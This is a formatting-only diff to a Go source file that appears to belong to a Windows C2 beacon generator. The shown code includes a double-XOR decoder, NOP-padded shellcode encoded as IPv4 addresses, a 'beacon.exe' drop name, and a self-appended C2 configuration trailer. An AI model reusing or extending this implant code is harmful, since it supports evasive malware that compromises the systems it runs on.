@@ -3,11 +3,11 @@
 package main
 
 import (
-	"os"
-	"path/filepath"
-	"os/exec"
 	"fmt"
 	"golang.org/x/sys/windows"
+	"os"
+	"os/exec"
+	"path/filepath"
 	"syscall"
 	"unsafe"
 )
@@ -411,7 +411,7 @@ func doubleXOR(data []byte, k1, k2 []byte) []byte {
 // own file, and the beacon reads the connection configuration from there.
 var _trailerJSON = []byte("__TRAILER_JSON__")
 
-var _padTail = 0            // injected by the generator: length of the 0x90 tail padded for IPv4 (trimmed after decoding)
+var _padTail = 0             // injected by the generator: length of the 0x90 tail padded for IPv4 (trimmed after decoding)
 var _dropName = "beacon.exe" // injected by the generator: the random drop filename
 
 // selfAppendTrailer idempotently appends the trailer to the end of its own file.
@@ -437,7 +437,10 @@ func selfAppendTrailer() {
 func appendTrailer(js []byte) []byte {
 	out := append([]byte{}, js...)
 	l := make([]byte, 4)
-	l[0] = byte(len(js)); l[1] = byte(len(js) >> 8); l[2] = byte(len(js) >> 16); l[3] = byte(len(js) >> 24)
+	l[0] = byte(len(js))
+	l[1] = byte(len(js) >> 8)
+	l[2] = byte(len(js) >> 16)
+	l[3] = byte(len(js) >> 24)
 	out = append(out, l...)
 	return append(out, []byte("GOC2CFG1")...)
 }
